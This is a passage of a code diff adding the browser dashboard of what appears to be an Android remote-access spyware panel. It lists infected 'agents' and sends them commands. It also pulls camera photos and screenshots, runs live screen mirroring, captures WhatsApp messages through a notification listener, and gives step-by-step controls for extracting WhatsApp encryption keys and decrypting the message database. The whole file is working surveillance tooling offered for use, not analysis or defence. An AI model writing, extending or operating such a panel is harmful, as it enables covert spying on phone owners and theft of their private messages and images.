+                        const agentIdShort = agent.agent_id.substring(0, 16) + '...';
+                        const lastSeen = new Date(agent.last_seen).toLocaleString();
+                        const statusClass = agent.online ? 'status-online' : 'status-offline';
+                        const statusText = agent.online ? 'Online' : 'Offline';
+                        const mirrorActive = agent.mirror_active || false;
+                        const mirrorIcon = mirrorActive ? '🟢' : '⚪';
+                        const mirrorText = mirrorActive ? 'Active' : 'Inactive';
+                        const mirrorBtnClass = mirrorActive ? 'mirror-active' : 'mirror-start';
+                        const mirrorBtnText = mirrorActive ? '⏹️' : '▶️';
+
+                        html += `
+                            <tr>
+                                <td>
+                                    <input type="checkbox" class="agent-checkbox" 
+                                           value="${agent.agent_id}" 
+                                           ${isSelected ? 'checked' : ''}
+                                           onchange="toggleAgent('${agent.agent_id}')">
+                                </td>
+                                <td>
+                                    <span class="agent-id" title="${agent.agent_id}">${agentIdShort}</span>
+                                </td>
+                                <td>${agent.device || 'Unknown'}</td>
+                                <td>${agent.android_version || 'Unknown'}</td>
+                                <td>${lastSeen}</td>
+                                <td><span class="${statusClass}">${statusText}</span></td>
+                                <td style="font-size:12px;">${mirrorIcon} ${mirrorText}</td>
+                                <td>
+                                    <div class="action-buttons">
+                                        <button class="cmd" onclick="openCommandModal('${agent.agent_id}')" title="Send Command">⚡</button>
+                                        <button onclick="viewResults('${agent.agent_id}')" title="View Results">📊</button>
+                                        <button onclick="viewPhotos('${agent.agent_id}')" title="Photos">📷</button>
+                                        <button onclick="viewScreenshots('${agent.agent_id}')" title="Screenshots">🖼️</button>
+                                        <button onclick="viewMirrorAgent('${agent.agent_id}')" title="Mirror View">🪞</button>
+                                        <button class="${mirrorBtnClass}" onclick="toggleMirror('${agent.agent_id}')" title="${mirrorActive ? 'Stop Mirror' : 'Start Mirror'}">
+                                            ${mirrorBtnText}
+                                        </button>
+                                        <button onclick="viewWhatsApp('${agent.agent_id}')" title="WhatsApp">💬</button>
+                                        <button onclick="viewWhatsAppDecrypt('${agent.agent_id}')" title="WhatsApp Decrypt">🔓</button>
+                                        <button class="ping" onclick="pingAgent('${agent.agent_id}')" title="Ping Agent">📶</button>
+                                    </div>
+                                </td>
+                            </tr>
+                        `;
+                    });
+
+                    tbody.innerHTML = html;
+                })
+                .catch(err => {
+                    console.error('Refresh agents error:', err);
+                });
+        }
+
+        // ==================== AGENT SELECTION ====================
+        function toggleAgent(agentId) {
+            if (selectedAgents.has(agentId)) {
+                selectedAgents.delete(agentId);
+            } else {
+                selectedAgents.add(agentId);
+            }
+            updateSelectAllState();
+        }
+
+        function toggleAllAgents() {
+            const checked = document.getElementById('selectAllCheckbox').checked;
+            document.querySelectorAll('.agent-checkbox').forEach(cb => {
+                cb.checked = checked;
+                if (checked) selectedAgents.add(cb.value);
+                else selectedAgents.delete(cb.value);
+            });
+        }
+
+        function selectAllAgents() {
+            document.querySelectorAll('.agent-checkbox').forEach(cb => {
+                cb.checked = true;
+                selectedAgents.add(cb.value);
+            });
+            document.getElementById('selectAllCheckbox').checked = true;
+        }
+
+        function updateSelectAllState() {
+            const checkboxes = document.querySelectorAll('.agent-checkbox');
+            document.getElementById('selectAllCheckbox').checked = 
+                checkboxes.length > 0 && Array.from(checkboxes).every(cb => cb.checked);
+        }
+
+        // ==================== COMMAND MODAL ====================
+        function openCommandModal(agentId) {
+            currentAgentId = agentId;
+            document.getElementById('targetAgentId').value = agentId;
+            document.getElementById('targetAgentDisplay').value = agentId;
+            document.getElementById('commandSelect').value = '';
+            document.getElementById('commandParams').value = '';
+            document.getElementById('commandModal').classList.add('active');
+        }
+
+        function closeModal(modalId) {
+            document.getElementById(modalId).classList.remove('active');
+            if (modalId === 'mirrorModal' && mirrorRefreshInterval) {
+                clearInterval(mirrorRefreshInterval);
+                mirrorRefreshInterval = null;
+            }
+        }
+
+        document.querySelectorAll('.modal').forEach(modal => {
+            modal.addEventListener('click', function(e) {
+                if (e.target === this) {
+                    this.classList.remove('active');
+                    if (this.id === 'mirrorModal' && mirrorRefreshInterval) {
+                        clearInterval(mirrorRefreshInterval);
+                        mirrorRefreshInterval = null;
+                    }
+                }
+            });
+        });
+
+        // ==================== EXECUTE COMMAND ====================
+        async function executeCommand(event) {
+            event.preventDefault();
+
+            const agentId = document.getElementById('targetAgentId').value;
+            let command = document.getElementById('commandSelect').value;
+            const params = document.getElementById('commandParams').value;
+
+            if (!command) {
+                alert('⚠️ Please select a command');
+                return;
+            }
+
+            if (command === 'SET_WALLPAPER' && params) {
+                command = command + ' ' + params;
+            }
+
+            const submitBtn = event.target.querySelector('button[type="submit"]');
+            submitBtn.disabled = true;
+            submitBtn.textContent = '⏳ Sending...';
+
+            try {
+                const response = await fetch('/api/command', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ agent_id: agentId, command: command })
+                });
+
+                const data = await response.json();
+
+                if (response.ok) {
+                    const status = data.sent ? '✅ Sent immediately' : '⏳ Queued (agent offline)';
+                    alert(`✅ Command sent!\n\nCommand: ${command}\nStatus: ${status}\nID: ${data.command_id || 'N/A'}`);
+                    closeModal('commandModal');
+                } else {
+                    alert('❌ Error: ' + (data.error || data.message || 'Unknown error'));
+                }
+            } catch (error) {
+                alert('❌ Error: ' + error.message);
+            } finally {
+                submitBtn.disabled = false;
+                submitBtn.textContent = '🚀 Execute';
+            }
+        }
+
+        // ==================== VIEW RESULTS ====================
+        async function viewResults(agentId) {
+            try {
+                const response = await fetch(`/api/results/${agentId}?limit=30`);
+                const results = await response.json();
+
+                let html = `
+                    <div style="margin-bottom:15px;display:flex;gap:10px;flex-wrap:wrap;align-items:center;">
+                        <button onclick="refreshResults('${agentId}')" class="btn btn-sm">🔄 Refresh</button>
+                        <span style="color:var(--text-muted);font-size:13px;">Showing ${results.length} results</span>
+                        <button onclick="viewResultsAll('${agentId}')" class="btn btn-sm btn-outline" style="margin-left:5px;">📊 All</button>
+                    </div>
+                `;
+
+                if (!results || results.length === 0) {
+                    html += `
+                        <div class="empty-state">
+                            <div class="icon">📭</div>
+                            <strong>No results yet</strong>
+                            <br><span style="font-size:13px;">Send a command to start collecting data</span>
+                        </div>
+                    `;
+                } else {
+                    results.forEach(r => {
+                        let content = r.result;
+                        if (typeof content === 'object') {
+                            content = JSON.stringify(content, null, 2);
+                        }
+
+                        let statusClass = '';
+                        if (content.includes('"status":"success"')) statusClass = 'status-success';
+                        else if (content.includes('"status":"error"')) statusClass = 'status-error';
+                        else if (content.includes('"status":"warning"')) statusClass = 'status-warning';
+
+                        html += `
+                            <div class="result-item">
+                                <div class="header">
+                                    <span class="command">${r.command}</span>
+                                    <span class="time">${new Date(r.created_at).toLocaleString()}</span>
+                                </div>
+                                <div class="content ${statusClass}">${content}</div>
+                            </div>
+                        `;
+                    });
+                }
+
+                document.getElementById('resultsContainer').innerHTML = html;
+                document.getElementById('resultsModal').classList.add('active');
+            } catch (error) {
+                alert('❌ Error: ' + error.message);
+            }
+        }
+
+        function refreshResults(agentId) {
+            viewResults(agentId);
+        }
+
+        async function viewResultsAll(agentId) {
+            try {
+                const response = await fetch(`/api/results_all/${agentId}`);
+                await response.json();
+                viewResults(agentId);
+            } catch (error) {
+                alert('❌ Error: ' + error.message);
+            }
+        }
+
+        // ==================== VIEW PHOTOS ====================
+        async function viewPhotos(agentId) {
+            try {
+                const response = await fetch(`/api/photos/${agentId}`);
+                const data = await response.json();
+
+                let html = `
+                    <div style="margin-bottom:15px;display:flex;gap:10px;flex-wrap:wrap;align-items:center;">
+                        <button onclick="refreshPhotos('${agentId}')" class="btn btn-sm">🔄 Refresh</button>
+                        <span style="color:var(--text-muted);font-size:13px;">📷 ${data.count || 0} photos</span>
+                    </div>
+                `;
+
+                if (!data.photos || data.photos.length === 0) {
+                    html += `
+                        <div class="empty-state">
+                            <div class="icon">📷</div>
+                            <strong>No photos yet</strong>
+                            <br><span style="font-size:13px;">Use CAMERA_SNAPSHOT to take photos</span>
+                        </div>
+                    `;
+                } else {
+                    html += '<div class="gallery-grid">';
+                    data.photos.forEach(photo => {
+                        html += `
+                            <div class="gallery-item">
+                                <img src="${photo.url}" onclick="window.open('${photo.url}','_blank')" 
+                                     onerror="this.style.display='none';this.parentElement.innerHTML='<div class=\\'file-icon\\'>🖼️</div><div class=\\'info\\'><span class=\\'filename\\'>${photo.filename}</span><br><span class=\\'size\\'>${photo.size_formatted}</span></div>'">
+                                <div class="info">
+                                    <div class="filename">${photo.filename}</div>
+                                    <div class="size">${photo.size_formatted}</div>
+                                    <div style="font-size:11px;color:var(--text-muted);">${new Date(photo.modified).toLocaleString()}</div>
+                                    <button onclick="window.open('${photo.url}','_blank')" class="btn btn-sm" style="margin-top:5px;">⬇️ Download</button>
+                                </div>
+                            </div>
+                        `;
+                    });
+                    html += '</div>';
+                }
+
+                document.getElementById('resultsContainer').innerHTML = html;
+                document.getElementById('resultsModal').classList.add('active');
+            } catch (error) {
+                alert('❌ Error: ' + error.message);
+            }
+        }
+
+        function refreshPhotos(agentId) {
+            viewPhotos(agentId);
+        }
+
+        // ==================== VIEW SCREENSHOTS ====================
+        async function viewScreenshots(agentId) {
+            try {
+                const response = await fetch(`/api/screenshots/${agentId}`);
+                const data = await response.json();
+
+                let html = `
+                    <div style="margin-bottom:15px;display:flex;gap:10px;flex-wrap:wrap;align-items:center;">
+                        <button onclick="refreshScreenshots('${agentId}')" class="btn btn-sm">🔄 Refresh</button>
+                        <span style="color:var(--text-muted);font-size:13px;">🖼️ ${data.count || 0} screenshots</span>
+                    </div>
+                `;
+
+                if (!data.screenshots || data.screenshots.length === 0) {
+                    html += `
+                        <div class="empty-state">
+                            <div class="icon">🖼️</div>
+                            <strong>No screenshots yet</strong>
+                            <br><span style="font-size:13px;">Use SCREENSHOT or start mirror</span>
+                        </div>
+                    `;
+                } else {
+                    html += '<div class="gallery-grid">';
+                    data.screenshots.forEach(ss => {
+                        html += `
+                            <div class="gallery-item">
+                                <img src="${ss.url}" onclick="window.open('${ss.url}','_blank')"
+                                     onerror="this.style.display='none';this.parentElement.innerHTML='<div class=\\'file-icon\\'>🖼️</div><div class=\\'info\\'><span class=\\'filename\\'>${ss.filename}</span><br><span class=\\'size\\'>${ss.size_formatted}</span></div>'">
+                                <div class="info">
+                                    <div class="filename">${ss.filename}</div>
+                                    <div class="size">${ss.size_formatted}</div>
+                                    <div style="font-size:11px;color:var(--text-muted);">${new Date(ss.modified).toLocaleString()}</div>
+                                    <button onclick="window.open('${ss.url}','_blank')" class="btn btn-sm" style="margin-top:5px;">⬇️ Download</button>
+                                </div>
+                            </div>
+                        `;
+                    });
+                    html += '</div>';
+                }
+
+                document.getElementById('resultsContainer').innerHTML = html;
+                document.getElementById('resultsModal').classList.add('active');
+            } catch (error) {
+                alert('❌ Error: ' + error.message);
+            }
+        }
+
+        function refreshScreenshots(agentId) {
+            viewScreenshots(agentId);
+        }
+
+        // ==================== MIRROR FUNCTIONS ====================
+
+        function toggleMirror(agentId) {
+            fetch(`/api/mirror/status/${agentId}`)
+                .then(r => r.json())
+                .then(data => {
+                    if (data.mirror_active) {
+                        stopMirror(agentId);
+                    } else {
+                        startMirror(agentId);
+                    }
+                })
+                .catch(() => {
+                    startMirror(agentId);
+                });
+        }
+
+        function startMirror(agentId) {
+            if (!confirm(`🪞 Start screen mirroring for agent ${agentId}?\n\nUser must accept screen recording permission on target device.`)) {
+                return;
+            }
+            
+            fetch(`/api/mirror/start/${agentId}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' }
+            })
+            .then(r => r.json())
+            .then(data => {
+                if (data.status === 'success') {
+                    alert(`✅ Mirror started!\n\nAgent: ${agentId}\nCommand ID: ${data.command_id}\n\n📌 Screenshots will appear in screenshots/ folder`);
+                    refreshAgents();
+                } else {
+                    alert(`⏳ Command queued: ${data.message || 'Agent may be offline'}`);
+                }
+            })
+            .catch(err => {
+                alert('❌ Error: ' + err.message);
+            });
+        }
+
+        function stopMirror(agentId) {
+            if (!confirm(`⏹️ Stop screen mirroring for agent ${agentId}?`)) {
+                return;
+            }
+            
+            fetch(`/api/mirror/stop/${agentId}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' }
+            })
+            .then(r => r.json())
+            .then(data => {
+                if (data.status === 'success') {
+                    alert('✅ Mirror stopped!');
+                    refreshAgents();
+                } else {
+                    alert('⏳ Command queued');
+                }
+            })
+            .catch(err => {
+                alert('❌ Error: ' + err.message);
+            });
+        }
+
+        function viewMirrorAgent(agentId) {
+            currentMirrorAgent = agentId;
+            openMirrorView(agentId);
+        }
+
+        function openMirrorView(agentId) {
+            const container = document.getElementById('mirrorContainer');
+            
+            let html = `
+                <div style="margin-bottom:15px;display:flex;gap:10px;flex-wrap:wrap;align-items:center;">
+                    <button onclick="refreshMirrorView()" class="btn btn-sm">🔄 Refresh</button>
+                    <span style="color:var(--text-muted);font-size:13px;">Agent: <strong style="color:var(--text-primary);">${agentId || 'Select an agent'}</strong></span>
+                    <button onclick="toggleMirror('${agentId}')" class="btn btn-sm btn-pink">🪞 Toggle Mirror</button>
+                    <button onclick="viewScreenshots('${agentId}')" class="btn btn-sm btn-outline">🖼️ All Screenshots</button>
+                </div>
+                <div class="mirror-container">
+                    <div style="text-align:center;padding:40px;color:var(--text-muted);">
+                        <div style="font-size:48px;margin-bottom:10px;">🪞</div>
+                        <strong>Loading mirror view...</strong>
+                        <br><span style="font-size:13px;">Check if mirror is active</span>
+                    </div>
+                </div>
+            `;
+            
+            container.innerHTML = html;
+            document.getElementById('mirrorModal').classList.add('active');
+            
+            if (mirrorRefreshInterval) {
+                clearInterval(mirrorRefreshInterval);
+            }
+            mirrorRefreshInterval = setInterval(() => {
+                refreshMirrorView(agentId);
+            }, 3000);
+            
+            refreshMirrorView(agentId);
+        }
+
+        function refreshMirrorView(agentId) {
+            const id = agentId || currentMirrorAgent;
+            if (!id) {
+                document.querySelector('.mirror-container').innerHTML = `
+                    <div style="text-align:center;padding:40px;color:var(--text-muted);">
+                        <div style="font-size:48px;margin-bottom:10px;">🪞</div>
+                        <strong>No agent selected</strong>
+                        <br><span style="font-size:13px;">Click on an agent's mirror button</span>
+                    </div>
+                `;
+                return;
+            }
+
+            fetch(`/api/mirror/status/${id}`)
+                .then(r => r.json())
+                .then(data => {
+                    const container = document.querySelector('.mirror-container');
+                    
+                    let html = '';
+                    
+                    if (data.latest_screenshot) {
+                        html += `
+                            <div style="position:relative;">
+                                <img src="${data.latest_screenshot}" class="mirror-frame" 
+                                     onerror="this.parentElement.innerHTML='<div style=\\'text-align:center;padding:40px;color:var(--text-muted);\\'><div style=\\'font-size:48px;margin-bottom:10px;\\'>🖼️</div><strong>No screenshot yet</strong><br><span style=\\'font-size:13px;\\'>Waiting for first frame...</span></div>'">
+                                <div class="mirror-overlay">
+                                    <span class="dot"></span>
+                                    Live ${data.screenshot_count || 0} frames
+                                </div>
+                            </div>
+                            <div class="mirror-controls">
+                                <button onclick="window.open('${data.latest_screenshot}','_blank')" class="btn btn-sm">⬇️ Download</button>
+                                <button onclick="viewScreenshots('${id}')" class="btn btn-sm btn-outline">📂 All</button>
+                                <button onclick="toggleMirror('${id}')" class="btn btn-sm ${data.mirror_active ? 'btn-danger' : 'btn-pink'}">
+                                    ${data.mirror_active ? '⏹️ Stop' : '▶️ Start'}
+                                </button>
+                                <span style="font-size:12px;color:var(--text-muted);margin-left:auto;">
+                                    ${data.mirror_active ? '🟢 Active' : '⚪ Inactive'} &bull; 
+                                    ${new Date().toLocaleTimeString()}
+                                </span>
+                            </div>
+                        `;
+                    } else {
+                        html += `
+                            <div style="text-align:center;padding:40px;color:var(--text-muted);">
+                                <div style="font-size:48px;margin-bottom:10px;">🪞</div>
+                                <strong>No mirror session found</strong>
+                                <br><span style="font-size:13px;">Start mirror to see live screen</span>
+                                <br><br>
+                                <button onclick="startMirror('${id}')" class="btn btn-pink">▶️ Start Mirror</button>
+                            </div>
+                        `;
+                    }
+                    
+                    html += `
+                        <div style="margin-top:12px;display:flex;gap:15px;flex-wrap:wrap;font-size:12px;color:var(--text-muted);padding:12px 16px;background:var(--bg-secondary);border-radius:8px;border:1px solid var(--border-color);">
+                            <span>Agent: <strong style="color:var(--text-secondary);">${id}</strong></span>
+                            <span>Status: ${data.online ? '🟢 Online' : '🔴 Offline'}</span>
+                            <span>Mirror: ${data.mirror_active ? '🟢 Active' : '⚪ Inactive'}</span>
+                            <span>Frames: ${data.screenshot_count || 0}</span>
+                        </div>
+                    `;
+                    
+                    container.innerHTML = html;
+                })
+                .catch(err => {
+                    const container = document.querySelector('.mirror-container');
+                    container.innerHTML = `
+                        <div style="text-align:center;padding:40px;color:var(--red);">
+                            <div style="font-size:48px;margin-bottom:10px;">❌</div>
+                            <strong>Error loading mirror</strong>
+                            <br><span style="font-size:13px;">${err.message}</span>
+                        </div>
+                    `;
+                });
+        }
+
+        // ==================== WHATSAPP ====================
+        async function viewWhatsApp(agentId) {
+            try {
+                const response = await fetch(`/api/whatsapp/${agentId}`);
+                const data = await response.json();
+
+                let html = `
+                    <div style="margin-bottom:15px;display:flex;gap:10px;flex-wrap:wrap;align-items:center;">
+                        <button onclick="refreshWhatsApp('${agentId}')" class="btn btn-sm">🔄 Refresh</button>
+                        <span style="color:var(--text-muted);font-size:13px;">💬 ${data.count || 0} captured messages</span>
+                        <button onclick="waDecryptAction('${agentId}','info')" class="btn btn-sm btn-warning" style="margin-left:10px;">🔓 Decrypt</button>
+                    </div>
+                `;
+
+                if (!data.messages || data.messages.length === 0) {
+                    html += `
+                        <div class="steps-box">
+                            <h4>📌 How to capture WhatsApp messages:</h4>
+                            <ol>
+                                <li>Click <span class="highlight">Cmd</span> on the agent</li>
+                                <li>Select <span class="highlight">WA_CAPTURE_START</span> and Execute</li>
+                                <li>Go to Settings → Notification Access</li>
+                                <li>Enable <span class="highlight">LazyAgent</span> notification listener</li>
+                                <li>Now all WhatsApp messages will be captured</li>
+                            </ol>
+                        </div>
+                        <div class="empty-state">
+                            <div class="icon">💬</div>
+                            <strong>No messages captured yet</strong>
+                            <br><span style="font-size:13px;">Follow the steps above to start capturing</span>
+                        </div>
+                    `;
+                } else {
+                    data.messages.forEach(msg => {
+                        html += `
+                            <div class="result-item">
+                                <div class="header">
+                                    <span class="command">${msg.filename}</span>
+                                    <span class="time">${new Date(msg.modified).toLocaleString()} (${msg.size_formatted})</span>
+                                </div>
+                                <div class="content" style="max-height:300px;font-size:11px;white-space:pre-wrap;font-family:monospace;">${msg.preview || 'No preview'}</div>
+                                <div style="margin-top:10px;">
+                                    <button onclick="window.open('${msg.url}','_blank')" class="btn btn-sm">⬇️ Download</button>
+                                </div>
+                            </div>
+                        `;
+                    });
+                }
+
+                document.getElementById('resultsContainer').innerHTML = html;
+                document.getElementById('resultsModal').classList.add('active');
+            } catch (error) {
+                alert('❌ Error: ' + error.message);
+            }
+        }
+
+        function refreshWhatsApp(agentId) {
+            viewWhatsApp(agentId);
+        }
+
+        // ==================== WHATSAPP DECRYPT ====================
+        async function viewWhatsAppDecrypt(agentId) {
+            let html = `
+                <div style="margin-bottom:15px;display:flex;gap:10px;flex-wrap:wrap;align-items:center;">
+                    <button onclick="refreshWhatsAppDecrypt('${agentId}')" class="btn btn-sm">🔄 Refresh</button>
+                </div>
+
+                <div class="steps-box">
+                    <h4>🔓 WhatsApp Decryption Guide</h4>
+                    <ol>
+                        <li>Click <span class="highlight">Get Info</span> to check WhatsApp status</li>
+                        <li>If rooted, click <span class="highlight">Extract Key</span> to get encryption key</li>
+                        <li>If not rooted, follow the backup instructions</li>
+                        <li>Click <span class="highlight">Decrypt DB</span> to decrypt the database</li>
+                    </ol>
+                </div>
+
+                <div style="display:flex;gap:10px;margin-bottom:20px;flex-wrap:wrap;">
+                    <button onclick="waDecryptAction('${agentId}','info')" class="btn btn-sm">📋 Get Info</button>
+                    <button onclick="waDecryptAction('${agentId}','extract_key')" class="btn btn-sm btn-warning">🔑 Extract Key</button>
+                    <button onclick="waDecryptAction('${agentId}','decrypt')" class="btn btn-sm btn-success">🔓 Decrypt DB</button>
+                </div>
+
+                <div id="waDecryptResult">
+                    <div class="empty-state">
+                        <div class="icon">🔐</div>
+                        <strong>Click a button above to start</strong>
+                    </div>
+                </div>
+
+                <div id="waDecryptData" style="margin-top:15px;"></div>
+            `;
+
+            document.getElementById('resultsContainer').innerHTML = html;
+            document.getElementById('resultsModal').classList.add('active');
+
+            waDecryptAction(agentId, 'info');
+        }
+
+        function refreshWhatsAppDecrypt(agentId) {
+            viewWhatsAppDecrypt(agentId);
+        }
+
+        async function waDecryptAction(agentId, action) {
+            const resultDiv = document.getElementById('waDecryptResult');
+            const dataDiv = document.getElementById('waDecryptData');
+
+            resultDiv.innerHTML = `
+                <div class="loading-text">
+                    <div class="spinner"></div>
+                    Processing ${action.replace('_', ' ')}...
+                </div>
+            `;
+            dataDiv.innerHTML = '';
+
+            try {
+                const response = await fetch(`/api/whatsapp_decrypt/${agentId}`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ action: action })
+                });
+
+                const data = await response.json();
+
+                if (data.status === 'success') {
+                    resultDiv.innerHTML = `
+                        <div style="background:rgba(34,197,94,0.1);padding:16px;border-radius:8px;border:1px solid var(--green);color:var(--green);">
+                            ✅ Command sent successfully! Command ID: ${data.command_id}
+                            <br><span style="font-size:13px;color:var(--text-muted);">Check results tab for output.</span>
+                        </div>
+                        <div style="margin-top:10px;display:flex;gap:10px;flex-wrap:wrap;">
+                            <button onclick="viewResults('${agentId}')" class="btn btn-sm">📊 View Results</button>
+                            <button onclick="waDecryptAction('${agentId}','info')" class="btn btn-sm btn-outline">🔄 Refresh Status</button>
+                        </div>
+                    `;
+
+                    await fetchWAStatus(agentId);
+                } else {
+                    resultDiv.innerHTML = `
+                        <div style="background:rgba(239,68,68,0.1);padding:16px;border-radius:8px;border:1px solid var(--red);color:var(--red);">
+                            ❌ Error: ${data.message || 'Unknown error'}
+                        </div>
+                    `;
+                }
+            } catch (error) {
+                resultDiv.innerHTML = `
+                    <div style="background:rgba(239,68,68,0.1);padding:16px;border-radius:8px;border:1px solid var(--red);color:var(--red);">
+                        ❌ Error: ${error.message}
+                    </div>
+                `;
+            }
+        }
+
+        async function fetchWAStatus(agentId) {
+            try {
+                const response = await fetch(`/api/whatsapp_decrypt_result/${agentId}`);
+                const results = await response.json();
+
+                const dataDiv = document.getElementById('waDecryptData');
+                if (results && results.length > 0) {
+                    let html = '<h4 style="margin-top:15px;margin-bottom:10px;color:var(--text-secondary);">📊 Recent WhatsApp Results</h4>';
+                    results.slice(0, 5).forEach(r => {
+                        let content = r.result;
+                        if (typeof content === 'object') {
+                            content = JSON.stringify(content, null, 2);
+                        }
+                        const borderColor = r.command.includes('DECRYPT') ? 'var(--green)' : 'var(--orange)';
+                        html += `
+                            <div class="result-item" style="border-left-color:${borderColor};">
+                                <div class="header">
+                                    <span class="command">${r.command}</span>
+                                    <span class="time">${new Date(r.created_at).toLocaleString()}</span>
+                                </div>
+                                <div class="content" style="max-height:200px;font-size:11px;">${content}</div>
+                            </div>
+                        `;
+                    });
+                    dataDiv.innerHTML = html;
+                }
+            } catch (error) {
+                // Silent fail
+            }
+        }
+
+        // ==================== PING AGENT ====================
+        async function pingAgent(agentId) {
+            try {
+                const response = await fetch(`/api/ping/${agentId}`, { method: 'POST' });
+                if (response.ok) {
+                    const data = await response.json();
+                    if (data.status === 'success') {
+                        alert('🏓 Pong received!\n\nAgent is online and responsive.');
+                    } else {
+                        alert('🏓 Agent responded but with status: ' + (data.status || 'unknown'));
+                    }
+                } else {
+                    alert('❌ No response from agent (offline or unreachable)');
+                }
+            } catch (error) {
+                alert('❌ Error: ' + error.message);
+            }
+        }
+
+        // ==================== HELP ====================
+        function showHelp() {
+            fetch('/api/help')
+                .then(r => r.json())
+                .then(data => {
+                    let html = `
+                        <div style="margin-bottom:15px;">
+                            <h4 style="color:var(--text-secondary);">📋 Available Commands (${data.count})</h4>
+                        </div>
+                        <div style="display:grid;grid-template-columns:1fr 1fr;gap:8px;font-size:13px;">
+                    `;
+
+                    data.commands.forEach(cmd => {
+                        html += `<div style="background:var(--bg-secondary);padding:6px 12px;border-radius:6px;font-family:monospace;font-size:12px;color:var(--text-secondary);border:1px solid var(--border-color);">${cmd}</div>`;
+                    });
+
+                    html += '</div>';
+
+                    document.getElementById('resultsContainer').innerHTML = html;
+                    document.getElementById('resultsModal').classList.add('active');
+                })
+                .catch(() => {
+                    alert('❌ Error loading help');
+                });
+        }
+
+        // ==================== LOGOUT ====================
+        function logout() {
+            if (confirm('Are you sure you want to logout?')) {
+                fetch('/logout')
+                    .then(() => {
+                        window.location.href = '/';
+                    })
+                    .catch(() => {
+                        window.location.href = '/';
+                    });
+            }
+        }
+
+        // ==================== KEYBOARD SHORTCUTS ====================
+        document.addEventListener('keydown', function(e) {
+            if (e.key === 'Escape') {
+                document.querySelectorAll('.modal.active').forEach(modal => {
+                    modal.classList.remove('active');
+                    if (modal.id === 'mirrorModal' && mirrorRefreshInterval) {
+                        clearInterval(mirrorRefreshInterval);
+                        mirrorRefreshInterval = null;
+                    }
+                });
+            }
+
+            if (e.ctrlKey && e.key === 'r') {
+                e.preventDefault();
+                refreshAgents();
+                updateStats();
+            }
+        });
+
+        // ==================== CLEANUP ====================
+        window.addEventListener('beforeunload', function() {
+            if (mirrorRefreshInterval) {
+                clearInterval(mirrorRefreshInterval);
+            }
+        });
+    </script>
+
+</body>
+</html>
